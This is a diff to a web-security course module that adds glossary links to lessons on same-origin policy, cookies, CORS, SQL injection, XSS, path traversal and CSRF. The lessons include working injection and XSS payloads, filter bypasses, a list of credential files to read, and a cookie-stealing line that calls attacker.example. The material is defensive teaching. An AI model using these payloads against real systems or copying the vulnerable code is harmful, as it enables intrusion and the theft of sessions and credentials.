@@ -336,7 +336,7 @@ export const m03 = {
   summary: 'The browser security model, then the classic bugs every web engineer must recognise: SQL injection, XSS, path traversal and CSRF. Exploit each one, then fix it.',
   intro: `You build web apps. This module shows what happens when someone uses them in ways you didn't plan. Each lesson takes one classic bug class, shows the vulnerable backend code, lets you exploit it in a simulated browser, and then shows the fix you would ship.
 
-The labs open in a **simulated browser** inside this page. It has an address bar, a **View source** tab, a **Network** tab with raw requests and responses, a **Cookies** editor and a **Request builder**. The servers are JavaScript functions in your tab, and the SQL labs run a real SQLite database compiled to WebAssembly, so the error messages are the real ones.`,
+The labs open in a **simulated browser** inside this page. It has an address bar, a **View source** tab, a **Network** tab with raw requests and responses, a **[[cookie|Cookies]]** editor and a **Request builder**. The servers are JavaScript functions in your tab, and the SQL labs run a real [[sqlite|SQLite]] database compiled to [[webassembly|WebAssembly]], so the error messages are the real ones.`,
   lessons: [
     /* ------------------------------------------------------------------ 1 */
     {
@@ -347,7 +347,7 @@ The labs open in a **simulated browser** inside this page. It has an address bar
       body: `
 ## The one rule everything else builds on
 
-A browser runs code from thousands of sites, often at the same time. The **same-origin policy (SOP)** keeps them apart: a script may read data only from its own **origin**.
+A browser runs code from thousands of sites, often at the same time. The **[[sop|same-origin policy]] (SOP)** keeps them apart: a script may read data only from its own **[[origin|origin]]**.
 
 An origin is the triple **scheme + host + port**:
 
@@ -355,7 +355,7 @@ An origin is the triple **scheme + host + port**:
 |---|---|---|
 | \`https://app.example.com/settings\` | Yes | The path doesn't matter |
 | \`http://app.example.com\` | No | Different scheme |
-| \`https://api.example.com\` | No | Different host (subdomains are separate origins) |
+| \`https://api.example.com\` | No | Different host ([[subdomain\\|subdomains]] are separate origins) |
 | \`https://app.example.com:8443\` | No | Different port |
 
 What SOP blocks is **reading**, not sending. A page on \`evil.example\` can still:
@@ -366,22 +366,22 @@ What SOP blocks is **reading**, not sending. A page on \`evil.example\` can stil
 
 It just can't read the response. Two big bug classes live in this gap:
 
-- **CSRF** abuses the fact that cross-site *requests* go out, with cookies attached.
-- **XSS** gets around SOP completely. If an attacker's script runs *inside* your origin, SOP protects the attacker, not you.
+- **[[csrf|CSRF]]** abuses the fact that cross-site *requests* go out, with [[cookie|cookies]] attached.
+- **[[xss|XSS]]** gets around SOP completely. If an attacker's script runs *inside* your origin, SOP protects the attacker, not you.
 
 ## Cookies and their flags
 
-Sessions are almost always a cookie. Its attributes decide who can see it and when the browser sends it:
+[[session|Sessions]] are almost always a cookie. Its attributes decide who can see it and when the browser sends it:
 
 | Attribute | Effect | What it stops |
 |---|---|---|
-| \`HttpOnly\` | JavaScript can't read it (\`document.cookie\` won't show it) | An XSS payload stealing the session token |
-| \`Secure\` | Sent only over HTTPS | Theft on open Wi-Fi or a downgraded connection |
-| \`SameSite=Strict\` | Never sent on cross-site requests | CSRF. Downside: users who arrive from a link look logged out |
+| [[httponly\\|\`HttpOnly\`]] | JavaScript can't read it (\`document.cookie\` won't show it) | An XSS [[payload\\|payload]] stealing the session token |
+| [[secure-cookie\\|\`Secure\`]] | Sent only over [[https\\|HTTPS]] | Theft on open Wi-Fi or a downgraded connection |
+| [[samesite\\|\`SameSite=Strict\`]] | Never sent on cross-site requests | CSRF. Downside: users who arrive from a link look logged out |
 | \`SameSite=Lax\` | Sent cross-site only on *top-level GET navigations* | CSRF via POST, \`fetch\` and iframes. **Not** a GET that changes state |
 | \`SameSite=None\` | Always sent (requires \`Secure\`) | Nothing. Use it only for real third-party embeds |
 | \`Domain\` / \`Path\` | Scope. Setting \`Domain\` *widens* the cookie to all subdomains | Leaving \`Domain\` out keeps the cookie on one host |
-| \`__Host-\` name prefix | The browser enforces \`Secure\`, \`Path=/\` and no \`Domain\` | A sibling subdomain overwriting your cookie |
+| [[host-prefix\\|\`__Host-\`]] name prefix | The browser enforces \`Secure\`, \`Path=/\` and no \`Domain\` | A sibling subdomain overwriting your cookie |
 
 Chrome and Edge treat a cookie with no \`SameSite\` attribute as \`Lax\`. Other browsers have their own defaults and protections, so don't rely on the default: set the attributes yourself.
 
@@ -389,11 +389,11 @@ Chrome and Edge treat a cookie with no \`SameSite\` attribute as \`Lax\`. Other 
 Set-Cookie: __Host-sid=8f2c...; Path=/; Secure; HttpOnly; SameSite=Lax
 \`\`\`
 
-"Same-site" is not the same as "same-origin". A **site** is the scheme plus the registrable domain, so \`https://a.example.com\` and \`https://b.example.com\` are *same-site* but *cross-origin*. SameSite does nothing against an attacker who controls a sibling subdomain.
+"[[same-site|Same-site]]" is not the same as "same-origin". A **site** is the scheme plus the registrable domain, so \`https://a.example.com\` and \`https://b.example.com\` are *same-site* but *cross-origin*. SameSite does nothing against an attacker who controls a sibling subdomain.
 
 ## CORS: relaxing SOP on purpose
 
-**Cross-Origin Resource Sharing** lets your API say "this other origin may read my responses". The browser sends \`Origin: https://app.example.com\` and your server answers with:
+**[[cors|Cross-Origin Resource Sharing]]** lets your API say "this other origin may read my responses". The browser sends \`Origin: https://app.example.com\` and your server answers with:
 
 \`\`\`http
 Access-Control-Allow-Origin: https://app.example.com
@@ -402,33 +402,33 @@ Access-Control-Allow-Credentials: true
 
 Things to know:
 
-- CORS is enforced **by the browser**. It doesn't protect your API from \`curl\`, and it is not authentication.
-- Requests that aren't "simple" (JSON bodies, custom headers, \`PUT\`/\`DELETE\`) trigger a **preflight** \`OPTIONS\` request first.
+- CORS is enforced **by the browser**. It doesn't protect your API from [[curl|\`curl\`]], and it is not [[authentication|authentication]].
+- Requests that aren't "simple" (JSON bodies, custom headers, \`PUT\`/\`DELETE\`) trigger a **[[preflight|preflight]]** \`OPTIONS\` request first.
 - The classic misconfiguration is **reflecting the request's \`Origin\`** together with \`Allow-Credentials: true\`. Then any website can read logged-in users' data. \`*\` can't be combined with credentials, so developers "fix" the error by echoing the Origin back, which allows every origin.
 - Allow an explicit list of origins, and compare whole strings. \`endsWith('example.com')\` also matches \`evilexample.com\`.
 
 ## The OWASP Top 10 as a map
 
-The OWASP Top 10 (2021 edition) ranks the risk categories that matter most in real applications. Use it as a checklist of *kinds* of bug, not a list of exploits.
+The [[owasp-top-10|OWASP Top 10]] (2021 edition) ranks the risk categories that matter most in real applications. Use it as a checklist of *kinds* of bug, not a list of exploits.
 
 | # | Category | Where this course covers it |
 |---|---|---|
-| A01 | Broken Access Control | Module 5 (IDOR, authorization); CSRF and path traversal here |
+| A01 | [[broken-access-control\\|Broken Access Control]] | Module 5 ([[idor\\|IDOR]], [[authorization\\|authorization]]); CSRF and path traversal here |
 | A02 | Cryptographic Failures | Module 7 |
-| A03 | Injection (includes XSS) | **This module**: SQL injection and XSS. More in Module 4 |
+| A03 | Injection (includes XSS) | **This module**: [[sqli\\|SQL injection]] and XSS. More in Module 4 |
 | A04 | Insecure Design | Throughout: most of the fixes here are design decisions |
-| A05 | Security Misconfiguration | Cookie flags, CORS, verbose errors (this module); XXE (Module 6) |
-| A06 | Vulnerable and Outdated Components | Module 11 (CVEs and N-days) |
+| A05 | Security Misconfiguration | Cookie flags, CORS, verbose errors (this module); [[xxe\\|XXE]] (Module 6) |
+| A06 | Vulnerable and Outdated Components | Module 11 ([[cve\\|CVEs]] and [[n-day\\|N-days]]) |
 | A07 | Identification and Authentication Failures | Module 5 |
-| A08 | Software and Data Integrity Failures | Module 6 (deserialization) |
+| A08 | Software and Data Integrity Failures | Module 6 ([[deserialization\\|deserialization]]) |
 | A09 | Security Logging and Monitoring Failures | Defense notes throughout |
-| A10 | Server-Side Request Forgery | Module 4 |
+| A10 | [[ssrf\\|Server-Side Request Forgery]] | Module 4 |
 
-The 2025 edition reshuffles this list: SSRF is folded into Broken Access Control, and software supply-chain failures and mishandling of exceptional conditions get their own entries. The underlying bug classes are the same, and they're what you need to recognise in code.
+The 2025 edition reshuffles this list: SSRF is folded into Broken Access Control, and software [[supply-chain|supply-chain]] failures and mishandling of exceptional conditions get their own entries. The underlying bug classes are the same, and they're what you need to recognise in code.
 
 ## Defense, in one paragraph
 
-Set cookie flags explicitly: \`HttpOnly; Secure; SameSite=Lax\` at least, and the \`__Host-\` prefix where you can. Keep CORS allowlists exact. Treat every byte from the client as untrusted until it's validated, and encode it for the context where it's used. The rest of this module applies that idea to SQL, HTML, file paths and requests.
+Set cookie flags explicitly: \`HttpOnly; Secure; SameSite=Lax\` at least, and the \`__Host-\` prefix where you can. Keep CORS [[allowlist|allowlists]] exact. Treat every byte from the client as untrusted until it's validated, and [[output-encoding|encode it for the context]] where it's used. The rest of this module applies that idea to SQL, HTML, file paths and requests.
 `,
       challenge: {
         type: 'quiz',
@@ -501,7 +501,7 @@ Type a single \`'\` as the username. The query becomes:
 SELECT * FROM users WHERE username = ''' AND password = ''
 \`\`\`
 
-The quotes no longer balance, and SQLite answers with \`unrecognized token\`. **An error caused by a lone quote is the classic sign of SQL injection.** If the app shows database errors to the user, as many do in development and too many still do in production, you also learn which database is behind it.
+The quotes no longer balance, and [[sqlite|SQLite]] answers with \`unrecognized token\`. **An error caused by a lone quote is the classic sign of [[sqli|SQL injection]].** If the app shows database errors to the user, as many do in development and too many still do in production, you also learn which database is behind it.
 
 ## Making the condition true
 
@@ -528,11 +528,11 @@ SELECT * FROM users WHERE username = 'admin'--' AND password = ''
 
 | Database | Line comment | Notes |
 |---|---|---|
-| SQLite, PostgreSQL, MSSQL, Oracle | \`--\` | |
+| SQLite, PostgreSQL, [[mssql\\|MSSQL]], Oracle | \`--\` | |
 | MySQL / MariaDB | \`-- \` (with a trailing space) or \`#\` | \`--\` without a space is *not* a comment in MySQL |
-| All | \`/* ... */\` | Block comment, also useful in the middle of a payload |
+| All | \`/* ... */\` | Block comment, also useful in the middle of a [[payload\\|payload]] |
 
-If a payload fails for no obvious reason, check the comment syntax, and check whether your trailing space survived URL encoding (\`+\` or \`%20\`).
+If a payload fails for no obvious reason, check the comment syntax, and check whether your trailing space survived [[url-encoding|URL encoding]] (\`+\` or \`%20\`).
 
 ## Why "escape the quotes" isn't the fix
 
@@ -540,7 +540,7 @@ The tempting fix is \`username.replace(/'/g, "''")\`. It works for this one quer
 
 ## The fix: parameterized queries
 
-With a parameterized (prepared) query, the SQL text and the values travel **separately**. The database parses the SQL first, with placeholders, and only then binds the values as data. A quote in a value is just a character: it can't change the structure of a query that has already been parsed.
+With a [[parameterized-query|parameterized (prepared) query]], the SQL text and the values travel **separately**. The database parses the SQL first, with [[placeholder|placeholders]], and only then binds the values as data. A quote in a value is just a character: it can't change the structure of a query that has already been parsed.
 
 \`\`\`js
 // Node (better-sqlite3): FIXED
@@ -560,11 +560,11 @@ cur.execute("SELECT id, password_hash FROM users WHERE username = %s", (username
 
 That code also has three other fixes:
 
-1. **Look the user up by name, then compare the password in code.** Passwords are stored as slow, salted hashes (argon2id, bcrypt or scrypt), never as plaintext that SQL can compare.
+1. **Look the user up by name, then compare the password in code.** Passwords are stored as slow, [[salt|salted]] [[hash|hashes]] ([[password-hashing|argon2id]], bcrypt or scrypt), never as [[plaintext|plaintext]] that SQL can compare.
 2. **Never show raw database errors** to users. Log them on the server and return a generic message.
-3. **ORMs parameterize for you**, until you use a raw-query escape hatch with string building: \`sequelize.query()\` or \`knex.raw()\` with a template string, Django's \`.raw()\` or \`.extra()\` with an f-string. Search your codebase for SQL built from strings.
+3. **[[orm|ORMs]] parameterize for you**, until you use a raw-query escape hatch with string building: \`sequelize.query()\` or \`knex.raw()\` with a template string, Django's \`.raw()\` or \`.extra()\` with an f-string. Search your codebase for SQL built from strings.
 
-Placeholders can stand in only for **values**. Table names, column names and \`ORDER BY\` directions can't be bound, so if they come from the user, map them through an allowlist:
+Placeholders can stand in only for **values**. Table names, column names and \`ORDER BY\` directions can't be bound, so if they come from the user, map them through an [[allowlist|allowlist]]:
 
 \`\`\`js
 const SORTABLE = { price: 'price', name: 'name', newest: 'created_at' }
@@ -574,7 +574,7 @@ const col = SORTABLE[req.query.sort] ?? 'name'
 ## Defense in depth
 
 - The app's database user should have only the privileges it needs: no \`DROP\`, no access to other schemas, no file functions.
-- Rate-limit and monitor login endpoints. A burst of \`'\` characters in the logs means someone is probing.
+- [[rate-limiting|Rate-limit]] and monitor login endpoints. A burst of \`'\` characters in the logs means someone is probing.
 `,
       challenge: {
         type: 'browser',
@@ -624,7 +624,7 @@ Alternative: username \`admin'--\` comments out only the password check.
       body: `
 ## From "bypass a check" to "read the database"
 
-The login bypass changed *which rows* a query returned. When a query's results are **shown on the page**, as in a search, a product list or a profile, you can go further: append a second query and have its rows displayed too. That's what \`UNION\` is for.
+The login bypass changed *which rows* a query returned. When a query's results are **shown on the page**, as in a search, a product list or a profile, you can go further: append a second query and have its rows displayed too. That's what [[union-injection|\`UNION\`]] is for.
 
 \`\`\`sql
 SELECT name, description, price FROM products WHERE name LIKE '%shoe%'
@@ -635,7 +635,7 @@ SELECT username, password, NULL FROM users
 \`UNION\` concatenates the results of two \`SELECT\`s. It has two rules:
 
 1. Both sides must return the **same number of columns**.
-2. The column types must be compatible. SQLite is relaxed about this; PostgreSQL and MSSQL are strict. \`NULL\` is compatible with everything, which is why payloads are full of \`NULL\`s.
+2. The column types must be compatible. [[sqlite|SQLite]] is relaxed about this; PostgreSQL and [[mssql|MSSQL]] are strict. \`NULL\` is compatible with everything, which is why [[payload|payloads]] are full of \`NULL\`s.
 
 ## The vulnerable code
 
@@ -711,15 +711,15 @@ If only **one** column is displayed, concatenate: \`username || ':' || password\
 
 Not every injection gives you output. The techniques get slower, but they still work:
 
-- **Error-based**: force a conversion error whose message contains the data.
-- **Boolean blind**: \`' AND substr((SELECT secret FROM t),1,1)='F'--\`. Does the page change?
-- **Time-based blind**: make the database sleep when a condition is true (\`pg_sleep\`, \`SLEEP()\`).
+- **[[error-based|Error-based]]**: force a conversion error whose message contains the data.
+- **[[blind-injection|Boolean blind]]**: \`' AND substr((SELECT secret FROM t),1,1)='F'--\`. Does the page change?
+- **[[time-based|Time-based blind]]**: make the database sleep when a condition is true (\`pg_sleep\`, \`SLEEP()\`).
 
-Tools like **sqlmap** automate all of these. Learn the techniques by hand first, so you know what the tool is doing and can tell when it's wrong.
+Tools like **[[sqlmap|sqlmap]]** automate all of these. Learn the techniques by hand first, so you know what the tool is doing and can tell when it's wrong.
 
 ## The fix
 
-The same as before: **parameterize**. A \`LIKE\` pattern is still a value, so bind it:
+The same as before: **[[parameterized-query|parameterize]]**. A \`LIKE\` pattern is still a value, so bind it:
 
 \`\`\`python
 # Flask: FIXED
@@ -739,12 +739,12 @@ const { rows } = await pool.query(
 )
 \`\`\`
 
-Escaping \`%\` and \`_\` in the Python version isn't the security fix: the placeholder is. It just stops users' own wildcards from matching more than they meant to, and from triggering cheap "match everything" scans of big tables.
+Escaping \`%\` and \`_\` in the Python version isn't the security fix: the [[placeholder|placeholder]] is. It just stops users' own wildcards from matching more than they meant to, and from triggering cheap "match everything" scans of big tables.
 
 ## Defense in depth
 
-- **Least privilege**: the web app's database user shouldn't be able to read tables the web app doesn't need. If secrets must be in the database, put them in a separate schema with a separate role.
-- Better, don't keep secrets like API keys in application tables at all. Use a secret manager.
+- **[[least-privilege|Least privilege]]**: the web app's database user shouldn't be able to read tables the web app doesn't need. If secrets must be in the database, put them in a separate schema with a separate role.
+- Better, don't keep secrets like [[api-key|API keys]] in application tables at all. Use a [[secret-manager|secret manager]].
 - Show generic error pages. In the lab, the \`ORDER BY\` error tells you the exact column count.
 `,
       challenge: {
@@ -799,7 +799,7 @@ Bonus: \`' OR 1=1--\` also shows the unreleased prototype, because it cancels th
       body: `
 ## SQL injection's sibling, in the browser
 
-Cross-site scripting (XSS) is injection where the interpreter is the **victim's browser**. The server takes input and puts it into an HTML page without encoding it, and the browser can't tell the site's markup from the attacker's.
+[[xss|Cross-site scripting]] (XSS) is injection where the interpreter is the **victim's browser**. The server takes input and puts it into an HTML page without encoding it, and the browser can't tell the site's markup from the attacker's.
 
 \`\`\`js
 // Express: VULNERABLE
@@ -808,17 +808,17 @@ app.get('/search', (req, res) => {
 })
 \`\`\`
 
-Visit \`/search?q=<script>alert(1)</script>\` and the page contains a real \`<script>\` element. It runs **in the site's origin**: the same-origin policy now protects the attacker's code, not you.
+Visit \`/search?q=<script>alert(1)</script>\` and the page contains a real \`<script>\` element. It runs **in the site's [[origin|origin]]**: the [[sop|same-origin policy]] now protects the attacker's code, not you.
 
-**Reflected** XSS means the payload travels in the request (usually the URL) and is echoed straight back. To hit someone, the attacker gets them to open a crafted link: in a phishing email, a chat message, or a redirect from another site.
+**[[reflected-xss|Reflected]]** XSS means the [[payload|payload]] travels in the request (usually the URL) and is echoed straight back. To hit someone, the attacker gets them to open a crafted link: in a [[phishing|phishing]] email, a chat message, or a redirect from another site.
 
 ## What an attacker does with it
 
-\`alert(1)\` is only the proof. A real payload, running as the victim on the victim's session, can:
+\`alert(1)\` is only the proof. A real payload, running as the victim on the victim's [[session|session]], can:
 
-- read anything the page can see: account details, CSRF tokens, API responses;
-- make **authenticated requests** with \`fetch()\`: change the email, add an SSH key, transfer money;
-- read \`document.cookie\` and send any cookie **without \`HttpOnly\`** to the attacker;
+- read anything the page can see: account details, [[csrf-token|CSRF tokens]], API responses;
+- make **authenticated requests** with \`fetch()\`: change the email, add an [[ssh-key|SSH key]], transfer money;
+- read \`document.cookie\` and send any [[cookie|cookie]] **without [[httponly|\`HttpOnly\`]]** to the attacker;
 - rewrite the page into a convincing fake login form.
 
 ## Contexts: where the input lands decides the payload
@@ -837,11 +837,11 @@ Notes on that table:
 
 - Inside a \`<script>\` block, the HTML parser looks for \`</script>\` **before** the JavaScript parser runs. Escaping quotes for JavaScript isn't enough: \`<\` must be encoded too. Safer still, put data in a \`data-\` attribute or a JSON block and read it from there.
 - \`href\` and \`src\` need a **scheme check** (allow \`https:\` and \`mailto:\`) as well as encoding.
-- Inserting HTML with \`innerHTML\` from data in \`location\`, \`postMessage\` or \`fetch\` results is **DOM XSS**. It's the same bug in your frontend code, and the server may never see the payload.
+- Inserting HTML with \`innerHTML\` from data in \`location\`, \`postMessage\` or \`fetch\` results is **[[dom-xss|DOM XSS]]**. It's the same bug in your frontend code, and the server may never see the payload.
 
 ## The fix: encode on output, for the context
 
-At the moment the data goes into the page, convert the characters that mean something in HTML into entities:
+At the moment the data goes into the page, convert the characters that mean something in HTML into [[html-entity|entities]]:
 
 | Character | Entity |
 |---|---|
@@ -851,7 +851,7 @@ At the moment the data goes into the page, convert the characters that mean some
 | \`"\` | \`&quot;\` |
 | \`'\` | \`&#39;\` |
 
-In practice you don't call an escape function by hand. **Use a template engine that auto-escapes**, and don't bypass it:
+In practice you don't call an escape function by hand. **Use a [[template-engine|template engine]] that [[auto-escaping|auto-escapes]]**, and don't bypass it:
 
 \`\`\`js
 // Express + an auto-escaping template engine: FIXED
@@ -864,19 +864,19 @@ return render_template("search.html", q=request.args.get("q", ""))
 # The bug comes back if you write {{ q | safe }} or Markup(q)
 \`\`\`
 
-React and Vue escape everything you interpolate. Their holes are \`dangerouslySetInnerHTML\`, \`v-html\`, \`href={userUrl}\` (\`javascript:\` URLs) and direct DOM manipulation. If you really need to render user-supplied HTML, run it through **DOMPurify** (client) or an equivalent allowlist sanitizer on the server (next lesson).
+React and Vue escape everything you interpolate. Their holes are \`dangerouslySetInnerHTML\`, \`v-html\`, \`href={userUrl}\` (\`javascript:\` URLs) and direct DOM manipulation. If you really need to render user-supplied HTML, run it through **[[dompurify|DOMPurify]]** (client) or an equivalent [[sanitizer|allowlist sanitizer]] on the server (next lesson).
 
 Why **on output** and not when the input arrives? Because only at output time do you know the context. The same string may go into HTML, a JSON API, a CSV export and an email subject, and each needs different encoding. Validating input ("a username matches \`[a-z0-9_]{3,20}\`") is good hygiene, but it doesn't replace encoding.
 
 ## Defense in depth: Content Security Policy
 
-A **CSP** header tells the browser which scripts it may run:
+A **[[csp|CSP]]** header tells the browser which scripts it may run:
 
 \`\`\`http
 Content-Security-Policy: script-src 'nonce-r4nd0m' 'strict-dynamic'; object-src 'none'; base-uri 'none'
 \`\`\`
 
-With a nonce-based policy, an injected \`<script>\` or \`onerror=\` handler doesn't run, because it doesn't carry this response's nonce. CSP doesn't remove the HTML injection itself (attackers can still inject forms and links), and \`'unsafe-inline'\` switches off most of its protection. Treat it as a seatbelt, not a fix.
+With a [[nonce|nonce]]-based policy, an injected \`<script>\` or \`onerror=\` handler doesn't run, because it doesn't carry this response's nonce. CSP doesn't remove the HTML injection itself (attackers can still inject forms and links), and \`'unsafe-inline'\` switches off most of its protection. Treat it as a seatbelt, not a fix.
 
 Also set \`HttpOnly\` on session cookies, so a single XSS bug doesn't also hand over the session token.
 `,
@@ -925,7 +925,7 @@ View source also shows that the copy in \`<input value="...">\` *is* encoded (\`
       body: `
 ## Like reflected XSS, but it runs for everyone
 
-In **stored** (persistent) XSS, the payload is saved (in a comment, a profile name, a support ticket) and served to **every** user who views that content. Nobody has to click a crafted link. Often the most valuable viewer is an **administrator** reviewing user content in a back-office panel.
+In **[[stored-xss|stored]]** (persistent) [[xss|XSS]], the [[payload|payload]] is saved (in a comment, a profile name, a support ticket) and served to **every** user who views that content. Nobody has to click a crafted link. Often the most valuable viewer is an **administrator** reviewing user content in a back-office panel.
 
 \`\`\`js
 // Express: VULNERABLE
@@ -943,7 +943,7 @@ The developer wanted users to be able to use \`<b>\` and \`<i>\`, so they didn't
 
 ## Why blacklists lose
 
-A blacklist tries to list everything dangerous. HTML offers far too many ways to run code:
+A [[denylist|blacklist]] tries to list everything dangerous. HTML offers far too many ways to run code:
 
 \`\`\`html
 <img src=x onerror=alert(1)>              <!-- broken image fires onerror -->
@@ -954,35 +954,35 @@ A blacklist tries to list everything dangerous. HTML offers far too many ways to
 <iframe srcdoc="<script>alert(1)</script>">
 \`\`\`
 
-There are **dozens of event-handler attributes**, and new ones arrive with new browser features. Filters also tend to fail in the same few ways:
+There are **dozens of [[event-handler|event-handler attributes]]**, and new ones arrive with new browser features. Filters also tend to fail in the same few ways:
 
 | Filter mistake | Bypass |
 |---|---|
 | Case-sensitive match on \`<script>\` | \`<ScRiPt>alert(1)</ScRiPt>\`: HTML tag names are case-insensitive |
 | Removes \`<script>\` only once | \`<scr<script>ipt>alert(1)</script>\`: removing the inner tag rebuilds the outer one |
 | Blocks \`<script>\` only | Any event handler, as above |
-| Blocks \`javascript:\` literally | HTML entities, or tab and newline characters inside the scheme |
-| Filters the input, then the data is decoded again later | Double URL encoding (\`%253C\`) |
+| Blocks \`javascript:\` literally | [[html-entity\\|HTML entities]], or tab and newline characters inside the scheme |
+| Filters the input, then the data is decoded again later | [[double-encoding\\|Double URL encoding]] (\`%253C\`) |
 
 The filter has to predict every quirk of the HTML parser. The attacker only needs to find one it missed.
 
 ## The impact: session theft and beyond
 
-Suppose the session cookie was set without \`HttpOnly\`:
+Suppose the [[session|session]] [[cookie|cookie]] was set without [[httponly|\`HttpOnly\`]]:
 
 \`\`\`html
 <img src=x onerror="new Image().src='https://attacker.example/c?'+document.cookie">
 \`\`\`
 
-Every visitor's session token is sent to the attacker, who pastes it into their own browser and is now logged in as that user. Without access to the cookie, the payload can still act **inside** the page (\`fetch('/admin/users', {method: 'POST', ...})\`), read CSRF tokens, or spread itself by posting copies of the payload. In 2005 the **Samy** worm infected over a million MySpace profiles in about a day this way.
+Every visitor's session token is sent to the attacker, who pastes it into their own browser and is now logged in as that user. Without access to the cookie, the payload can still act **inside** the page (\`fetch('/admin/users', {method: 'POST', ...})\`), read [[csrf-token|CSRF tokens]], or spread itself by posting copies of the payload. In 2005 the **[[samy-worm|Samy]]** worm infected over a million MySpace profiles in about a day this way.
 
 So \`HttpOnly\` is worth setting, but it removes only one consequence of the bug.
 
 ## The fix
 
-**1. Escape on output by default.** If users don't need formatting, store plain text and escape it when rendering. That's the auto-escaping template from the last lesson.
+**1. [[output-encoding|Escape on output]] by default.** If users don't need formatting, store plain text and escape it when rendering. That's the [[auto-escaping|auto-escaping]] template from the last lesson.
 
-**2. If you must accept rich text, use an allowlist sanitizer.** It parses the HTML properly and keeps only elements and attributes known to be safe, instead of trying to remove the dangerous ones.
+**2. If you must accept rich text, use an [[sanitizer|allowlist sanitizer]].** It parses the HTML properly and keeps only elements and attributes known to be safe, instead of trying to remove the dangerous ones.
 
 \`\`\`js
 // Node: FIXED
@@ -1001,11 +1001,11 @@ clean = nh3.clean(message, tags={"b", "i", "em", "strong", "a", "p", "br"},
                   attributes={"a": {"href"}}, url_schemes={"https", "mailto"})
 \`\`\`
 
-On the client, **DOMPurify** does the same for HTML you're about to put into the DOM. Better still, use a restricted markup language such as Markdown with raw HTML turned off, so users can't send HTML at all.
+On the client, **[[dompurify|DOMPurify]]** does the same for HTML you're about to put into the DOM. Better still, use a restricted markup language such as Markdown with raw HTML turned off, so users can't send HTML at all.
 
 **3. Sanitize when you render, not only when you store.** Data reaches your database from many places: imports, admin tools, old rows saved before the filter existed. Sanitizing at render time covers all of them.
 
-**4. Defense in depth**: \`HttpOnly\` session cookies, a nonce-based CSP, and admin panels on a separate origin, so an XSS in user content can't drive them.
+**4. [[defense-in-depth|Defense in depth]]**: \`HttpOnly\` session cookies, a [[nonce|nonce]]-based [[csp|CSP]], and admin panels on a separate [[origin|origin]], so an XSS in user content can't drive them.
 `,
       challenge: {
         type: 'browser',
@@ -1081,19 +1081,19 @@ Extra \`../\` are harmless, because the parent of \`/\` is \`/\`. Attackers usua
 
 ## What's worth reading
 
-With a file-read primitive, start with files the web server's user can read:
+With a file-read [[primitive|primitive]], start with files the web server's user can read:
 
 | File | Why |
 |---|---|
-| \`/etc/passwd\` | Proves the bug. Lists users and their home directories |
-| The app's own source and config: \`app.py\`, \`.env\`, \`config/*.yml\`, \`web.config\` | Database passwords, API keys, signing secrets |
-| \`/proc/self/environ\`, \`/proc/self/cmdline\` | The process's environment variables and arguments: secrets again |
+| [[etc-passwd\\|\`/etc/passwd\`]] | Proves the bug. Lists users and their home directories |
+| The app's own source and config: \`app.py\`, [[dotenv\\|\`.env\`]], \`config/*.yml\`, \`web.config\` | Database passwords, [[api-key\\|API keys]], [[signing-secret\\|signing secrets]] |
+| \`/proc/self/environ\`, \`/proc/self/cmdline\` | The process's [[environment-variable\\|environment variables]] and arguments: secrets again |
 | \`~/.ssh/id_rsa\`, \`~/.aws/credentials\`, \`~/.git-credentials\` | Keys to other systems |
 | Log files | Sometimes the way to turn file *inclusion* into code execution |
 
-A stolen **signing secret** (a JWT key, Rails' \`secret_key_base\`, Django's \`SECRET_KEY\`) often leads further: forged sessions, and sometimes remote code execution.
+A stolen **signing secret** (a [[jwt|JWT]] key, Rails' \`secret_key_base\`, Django's \`SECRET_KEY\`) often leads further: forged [[session|sessions]], and sometimes [[rce|remote code execution]].
 
-**LFI (local file inclusion)** is the more dangerous variant. There the path is passed to something that *executes* the file, such as PHP's \`include\` or a template engine loading a template by name, not just to something that returns it.
+**[[lfi|LFI]] (local file inclusion)** is the more dangerous variant. There the path is passed to something that *executes* the file, such as PHP's \`include\` or a [[template-engine|template engine]] loading a template by name, not just to something that returns it.
 
 ## Why the obvious filters fail
 
@@ -1101,9 +1101,9 @@ A stolen **signing secret** (a JWT key, Rails' \`secret_key_base\`, Django's \`S
 |---|---|
 | \`name.replace("../", "")\` (one pass) | \`....//\`: removing the inner \`../\` leaves \`../\` |
 | Blocks \`../\` but not \`..\\\` | Windows servers accept backslashes as separators |
-| Checks the raw string, but the framework decodes it again later | \`%2e%2e%2f\`, or double encoding: \`%252e%252e%252f\` |
-| "Must start with \`/var/www/files\`", checked on the *unnormalized* string | \`/var/www/files/../../../etc/passwd\` starts with it |
-| "Must end with \`.pdf\`" | Old C-based runtimes cut the string at a null byte (\`%00\`). Today you need a file that really ends that way, or another bug |
+| Checks the raw string, but the framework decodes it again later | \`%2e%2e%2f\`, or [[double-encoding\\|double encoding]]: \`%252e%252e%252f\` |
+| "Must start with \`/var/www/files\`", checked on the *[[normalization\\|unnormalized]]* string | \`/var/www/files/../../../etc/passwd\` starts with it |
+| "Must end with \`.pdf\`" | Old C-based runtimes cut the string at a [[null-byte\\|null byte]] (\`%00\`). Today you need a file that really ends that way, or another bug |
 | Absolute paths not considered | In Python, \`os.path.join(BASE, "/etc/passwd")\` returns \`/etc/passwd\` |
 
 The last row catches many developers: Python's \`os.path.join\` and Node's \`path.resolve\` both throw away everything before an absolute argument.
@@ -1146,7 +1146,7 @@ res.sendFile(target)
 
 The order matters: **normalize first, check second.** The check then runs against the path the OS will actually open, so encoded dots, doubled slashes and \`....//\` tricks no longer matter. Note the \`BASE + path.sep\`: without the separator, \`/var/www/reportly/files-old\` would pass a \`startsWith\` check.
 
-Defense in depth: run the app as a user that can't read anything it doesn't need, keep secrets out of files on the app's filesystem (inject them as environment variables at runtime, or use a secret manager), and run the app in a container with a minimal, read-only filesystem.
+[[defense-in-depth|Defense in depth]]: run the app as a user that can't read anything it doesn't need, keep secrets out of files on the app's filesystem (inject them as environment variables at runtime, or use a [[secret-manager|secret manager]]), and run the app in a [[container|container]] with a minimal, read-only filesystem.
 `,
       challenge: {
         type: 'browser',
@@ -1198,9 +1198,9 @@ The app's config file lives outside the web root, and it contains the signing ke
       body: `
 ## The confused browser
 
-The **browser** attaches cookies automatically to requests going to the site that set them, no matter which page triggered the request. If your server decides "this request is from Alice" only because Alice's cookie came with it, then any page Alice visits can send requests *as Alice*.
+The **browser** attaches [[cookie|cookies]] automatically to requests going to the site that set them, no matter which page triggered the request. If your server decides "this request is from Alice" only because Alice's cookie came with it, then any page Alice visits can send requests *as Alice*.
 
-That is **cross-site request forgery**. The attacker can't read the response (SOP blocks that), but usually doesn't need to: the state change *is* the attack.
+That is **[[csrf|cross-site request forgery]]**. The attacker can't read the response ([[sop|SOP]] blocks that), but usually doesn't need to: the state change *is* the attack.
 
